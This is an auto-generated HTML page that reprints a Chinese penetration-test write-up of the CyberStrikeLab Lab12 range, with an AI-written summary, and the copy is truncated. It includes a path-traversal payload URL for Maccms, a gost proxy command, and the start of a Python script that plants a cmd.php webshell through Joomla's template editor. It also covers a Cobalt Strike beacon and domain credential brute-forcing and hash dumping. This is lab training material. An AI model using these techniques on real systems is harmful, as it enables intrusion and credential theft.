@@ -1,0 +1,322 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>CyberStrikeLab Lab12 弱口令打穿内网 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>CyberStrikeLab Lab12 弱口令打穿内网</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-04-02
+ · 作者：luther · <a href="https://xz.aliyun.com/news/91832" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">企业安全</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">主机安全</span>：无文件攻击、防御规避、横向移动、权限提升、持久化        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">攻击事件背景：本文为 CyberStrikeLab 靶场系列 Lab12 的渗透测试复盘文章，模拟典型企业内网环境。攻击路径从外网边界 Web 服务（RuoYi 管理系统）切入，经内网穿透、横向移动、权限维持，最终攻克域控制器（DC），核心主题为&#39;弱口令打穿内网&#39;，完整演示了一条企业内网渗透杀伤链。
+
+时间线：
+1. 外网突破：访问 172.66.77.88 识别出 RuoYi 框架，对 Apache Shiro rememberMe Cookie 进行密钥爆破成功，具备反序列化攻击基础；
+2. 内存马注入与权限提升：为规避杀软对物理文件的扫描，通过 Shiro 反序列化向 JVM 注入冰蝎/蚁剑类型内存马，蚁剑连接获取 Flag1，随后上传 CS 木马 artifact.exe 建立 Beacon 隧道回传权限；
+3. 内网横向准备：入口主机 ipconfig 发现双网卡（第二网卡位于 10.10.10.0/24 网段），运行 gost 搭建 SOCKS5 代理（端口 9002）；
+4. 苹果 CMS（10.10.10.8）：fscan 扫描发现目标，使用 admin/cslab 弱口令登录后台，利用模板管理处任意文件读取漏洞（路径穿越）读取配置文件与 Flag2；同时发现遗留 Webshell 1.php（密码 maccms），蚁剑连接上线 CS 并抓取本地 Hash；
+5. Joomla（10.10.10.66:8080）：利用低版本 Joomla 3.6 信息泄露与配置不当，编写 Python 自动化脚本（经 proxychains4 走代理）模拟登录后台，通过模板编辑功能新建 cmd.php 实现 RCE，whoami 显示 nt authority\system，上线 CS 获取 Flag3；
+6. 域控突破：发现 10.10.10.66 安装 Active Directory Certificate Services，BloodHound 收集域内血缘关系，原计划 ESC8 证书攻击路径；因路径繁琐改用针对性字典爆破域管理员，获得 administrator:cs1ab@iwu，使用 impacket-wmiexec 横向连接域控 10.10.10.5，导出全域 Hash，渗透任务完成。
+
+攻击原理：
+- Shiro 反序列化：rememberMe Cookie 采用 AES 加密，弱密钥可被爆破，伪造恶意序列化数据实现远程代码执行；
+- 内存马（无文件攻击）：将 Webshell 逻辑动态注册进 JVM 内存（Filter/Servlet/Listener 等组件），全程不落盘，规避杀软文件扫描，兼具防御规避与临时权限维持能力；
+- 弱口令爆破：基于靶场特征字符串（cslab、cs1ab）生成针对性字典，对 CMS 后台及域管理员账户实施爆破；
+- 任意文件读取：Maccms 后台模板管理参数未过滤，路径穿越读取 inc/config/config.php 等敏感文件；
+- Joomla 模板编辑 RCE：后台模板管理可新建/编辑 PHP 文件，写入 cmd.php 获得命令执行；
+- AD 域攻击：BloodHound 域内关系分析、AD CS ESC8 攻击路径（备选）、wmiexec 远程执行与凭据复用。
+
+攻击详情：攻击链共四层跳转——外网入口主机（RuoYi+Shiro）→苹果 CMS 主机→Joomla 主机（SYSTEM 权限）→域控制器。横向移动依托 gost SOCKS5 代理与 proxychains4 实现内网穿透；凭据获取贯穿全程（本地 Hash 抓取、域管理员明文爆破）；最终通过 impacket-wmiexec 以域管理员身份横向连接域控并导出全域 Hash，实现全域控制。
+
+攻击特征：
+- 完整杀伤链：初始访问→执行→防御规避→凭据获取→内网探测→横向移动→权限提升→域控制，可映射 MITRE ATT&amp;CK 多项战术技术（T1110 暴力破解、T1078 有效账户、T1210 远程服务利用、T1021 WMI 远程执行、T1055 进程注入/内存马、T1003 凭据转储、T1558 AD CS 攻击等）；
+- 无文件攻击与防御规避：内存马注入 JVM，规避杀软对物理文件的扫描；
+- 横向移动特征显著：多跳渗透、双网卡利用、SOCKS5 代理隧道、WMI 远程执行；
+- 权限提升路径清晰：Web 权限→nt authority\system→域管理员；
+- 持久化/权限维持：通过内存马、CS Beacon 及 Webshell 维持多主机立足点，文章明确将权限维持列为攻击链环节；
+- 弱口令贯穿全程：后台弱口令（admin/cslab）、遗留 Webshell 弱密码（maccms）、域管理员弱口令（cs1ab@iwu）；
+- 非预期解法：放弃 AD CS ESC8 复杂攻击路径，以针对性字典爆破直接拿下域控；
+- 工具链：Shiro 综合渗透工具、蚁剑/冰蝎、Cobalt Strike、fscan、gost、BloodHound、impacket。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-19T22:26:32</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">CyberStrikeLab Lab12 弱口令打穿内网
+0x01 环境说明
+模拟了一个典型的企业内网环境。目标从外网边界 Web 服务开始，经过内网穿透、横向移动、权限维持，最终通过对域环境的分析与非预期解法，成功攻克域控制器（DC）。
+初始入口：
+172.66.77.88
+(RuoYi)
+内网网段：
+10.10.10.0/24
+攻击机：
+Kali Linux
+拓扑
+0x02 外网侧：RuoYi 框架突破与立足
+2.1 Shiro 弱密钥识别
+通过访问
+172.66.77.88
+，确认目标为基于
+RuoYi (若依)
+框架开发的管理系统。该系统常集成 Apache Shiro 插件用于身份验证。
+漏洞利用：
+使用 Shiro 综合渗透工具对
+rememberMe
+Cookie 进行密钥爆破。
+结果：
+成功匹配到加密密钥，具备了执行反序列化攻击的基础。
+2.2 内存马注入与权限提升
+为了规避杀软对物理文件的扫描，我们通过 Shiro 反序列化漏洞向 JVM 注入
+Behinder/AntSword 类型的内存马
+。
+蚁剑上线：
+成功连接内存马并获取 Flag1。
+CS 联动：
+考虑到内网渗透的便利性，上传
+artifact.exe
+（CS 木马）并通过蚁剑执行，将权限通过 Beacon 隧道回传给 Cobalt Strike。
+0x03 内网侧：横向移动与双网卡渗透
+3.1 信息收集与隧道搭建
+在入口主机执行
+ipconfig
+，发现其存在第二块网卡，IP 地址属于
+10.10.10.0/24
+网段。
+为了访问内网，我们在入口主机运行
+gost
+建立 SOCKS5 代理：
+Bash
+gost -L socks5://:9002
+3.2 苹果 CMS (10.10.10.8) 漏洞挖掘
+使用
+fscan
+扫描发现
+10.10.10.8
+运行着苹果 CMS (Maccms)。
+后台爆破：
+尝试
+admin / cslab
+安全码也为cslab 弱口令成功登录。
+任意文件读取：
+经过源码对比与审计，定位到后台模板管理处的漏洞。
+Payload:
+http://10.10.10.8/admin%20/index.php?m=template-adsinfo-file-../../inc/config/config.php
+获取 Flag2：
+直接读取配置文件和系统根目录下的 flag。
+同时，通过文件读取发现服务器上已有一个被前人留下的 Webshell
+1.php
+，获取其密码
+maccms
+后直接蚁剑连接并上线 CS，成功抓取其本地 Hash。
+0x04 目标侧：Joomla RCE 与系统接管 (10.10.10.66)
+4.1 Joomla 3.6 漏洞扫描
+对
+10.10.10.66:8080
+扫描发现其 Joomla 版本较低（3.6.x），存在信息泄露及配置不当导致的 RCE 风险。
+4.2 自动化 RCE 脚本执行
+编写 Python 脚本，通过
+proxychains4
+调用代理。脚本逻辑为：
+模拟登录后台。
+利用模板编辑功能新建一个名为
+cmd.php
+的文件。
+import requests
+from bs4 import BeautifulSoup
+import argparse
+import sys
+import base64
+import re
+
+def get_csrf_token(soup):
+    token_input = soup.find(&#39;input&#39;, type=&#39;hidden&#39;, value=&#39;1&#39;)
+    if token_input and len(token_input.get(&#39;name&#39;, &#39;&#39;)) == 32:
+        return token_input[&#39;name&#39;]
+    for inp in soup.find_all(&#39;input&#39;, type=&#39;hidden&#39;):
+        name = inp.get(&#39;name&#39;)
+        if name and len(name) == 32:
+            return name
+    return None
+
+def login(session, admin_url, username, password):
+    print(f&#34;[*] Attempting login at {admin_url}&#34;)
+    try:
+        resp = session.get(admin_url)
+        resp.raise_for_status()
+    except Exception as e:
+        print(f&#34;[-] Error accessing login page: {e}&#34;)
+        return False
+    soup = BeautifulSoup(resp.text, &#39;html.parser&#39;)
+    token = get_csrf_token(soup)
+    if not token: return False
+    login_data = {
+        &#39;username&#39;: username,
+        &#39;passwd&#39;: password,
+        &#39;option&#39;: &#39;com_users&#39;,
+        &#39;task&#39;: &#39;login&#39;,
+        &#39;return&#39;: &#39;&#39;,
+        token: &#39;1&#39;
+    }
+    try:
+        resp = session.post(admin_url, data=login_data)
+        if &#34;Log out&#34; in resp.text or &#34;Control Panel&#34; in resp.text:
+            print(&#34;[+] Login successful!&#34;)
+            return True
+        else:
+            print(&#34;[-] Login failed.&#34;)
+            return False
+    except Exception as e:
+        print(f&#34;[-] Error during login: {e}&#34;)
+        return False
+
+def inject_shell(session, admin_base_url, template_id, file_path, shell_code):
+    b64_file = base64.b64encode(file_path.encode()).decode()
+    edit_url = f&#34;{admin_base_url}?option=com_templates&amp;view=template&amp;id={template_id}&amp;file={b64_file}&#34;
+    print(f&#34;[*] Accessing template editor: {edit_
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
